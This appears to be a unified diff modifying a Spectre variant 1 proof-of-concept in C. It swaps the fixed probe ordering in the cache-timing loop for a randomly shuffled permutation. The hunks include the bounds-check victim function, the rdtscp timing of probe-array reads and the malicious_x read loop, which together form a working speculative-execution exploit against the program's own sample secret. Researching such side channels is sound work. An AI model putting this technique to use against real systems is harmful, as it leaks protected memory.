@@ -1,0 +1,29 @@
+--- spectre.c	2026-11-20 20:18:24.162391156 +0000
++++ spectre_shuffled.c	2026-11-20 20:20:49.216963700 +0000
+@@ -37,7 +37,7 @@
+ char * secret = "This is some sample sensitive data";
+ char * secret2= "This is some other sample sensitive data";
+ 
+-uint8_t temp = 0; /* Used so compiler won’t optimize out victim_function() */
++uint8_t temp = 0; uint8_t perm[256];
+ 
+ void victim_function(size_t x) {
+   if (x < array1_size) {
+@@ -85,7 +85,7 @@
+ 
+     /* Time reads. Order is lightly mixed up to prevent stride prediction */
+     for (i = 0; i < 256; i++) {
+-      mix_i = ((i * 167) + 13) & 255;
++      mix_i = perm[i];
+       addr = & array2[mix_i * 512];
+       time1 = __rdtscp( & junk); /* READ TIMER */
+       junk = * addr; /* MEMORY ACCESS TO TIME */
+@@ -128,6 +128,8 @@
+     sscanf(argv[2], "%d", & len);
+   }
+ 
++  for (i = 0; i < 256; i++) perm[i] = i;
++  for (i = 255; i > 0; i--) { int r = rand() % (i + 1); uint8_t t = perm[i]; perm[i] = perm[r]; perm[r] = t; }
+   printf("Reading %d bytes:\n", len);
+   while (--len >= 0) {
+     printf("Reading at malicious_x = %p... ", (void * ) malicious_x);
